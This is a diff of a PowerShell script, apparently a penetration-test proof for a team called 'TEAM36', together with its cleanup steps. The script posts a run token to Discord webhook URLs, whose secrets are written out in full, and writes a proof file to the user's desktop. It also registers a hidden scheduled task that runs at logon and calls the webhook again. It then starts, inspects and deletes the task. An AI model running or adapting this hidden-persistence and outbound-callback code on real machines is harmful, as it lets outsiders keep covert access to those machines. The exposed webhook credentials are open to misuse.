@@ -1,15 +1,28 @@
 Testing code pwsh:
 
+$id    = "7f3a"
+$token = "TEAM36-RUN-$id"
+$hook  = "https://discord.com/api/webhooks/1579534968294613052/hBtbB9J_N33JhL6ThX5_FHjkXfI9YftO9uvZ9akv46lF1rltT--V3ifGr_pqmP17dq_U"
+
+Write-Host "== Team36 security check =="
+cmd /c ver
+ipconfig | Select-String "IPv4"            # visible, harmless; don't screenshot if it reveals anything sensitive
+try { Invoke-RestMethod -Uri $hook -Method Post -ContentType 'application/json' -Body (@{content=$token} | ConvertTo-Json) } catch {}
+"PENTEST-PROOF $token $(Get-Date -Format o)" | Out-File "$env:USERPROFILE\Desktop\pentest-proof-$token.txt"
+Write-Host "Check complete."
+
+
 whoami
 
-schtasks /Create /TN "PENTEST-PROOF-TEAM36" /SC ONLOGON /RU "%USERNAME%" /F /TR "powershell -NoProfile -WindowStyle Hidden -Command \"Invoke-RestMethod -Uri 'https://discord.com/api/webhooks/1579529281640337510/WIQm-g4ByhNhMgBP5Wiugh774DNnejOgWolzTMsu1zFtDFcP8MSGKui-2ynUdl7oGAAq' -Method Post -ContentType 'application/json' -Body (@{content='TEAM36-PERSIST-7f3a'} | ConvertTo-Json)\""
+$hook = 'https://discord.com/api/webhooks/1579534968294613052/hBtbB9J_N33JhL6ThX5_FHjkXfI9YftO9uvZ9akv46lF1rltT--V3ifGr_pqmP17dq_U'   
+$cmd  = "Invoke-RestMethod -Uri '$hook' -Method Post -ContentType 'application/json' -Body (@{content='TEAM36-PERSIST-7f3a'} | ConvertTo-Json)"
+$action  = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument "-NoProfile -WindowStyle Hidden -Command `"$cmd`""
+$trigger = New-ScheduledTaskTrigger -AtLogOn
+Register-ScheduledTask -TaskName 'PENTEST-PROOF-TEAM36' -Action $action -Trigger $trigger -Force
 
-schtasks /Run /TN "PENTEST-PROOF-TEAM36"
-
-schtasks /Query /TN "PENTEST-PROOF-TEAM36" /V /FO LIST
-
-
-schtasks /Delete /TN "PENTEST-PROOF-TEAM36" /F
-schtasks /Query /TN "PENTEST-PROOF-TEAM36"
+Start-ScheduledTask      -TaskName 'PENTEST-PROOF-TEAM36'                    # fires it → watch for the Discord message
+Get-ScheduledTask        -TaskName 'PENTEST-PROOF-TEAM36' | Format-List *    # screenshot this
+Unregister-ScheduledTask -TaskName 'PENTEST-PROOF-TEAM36' -Confirm:$false    # cleanup
+Get-ScheduledTask        -TaskName 'PENTEST-PROOF-TEAM36'                    # must error "No MSFT_ScheduledTask…" = gone
 
 
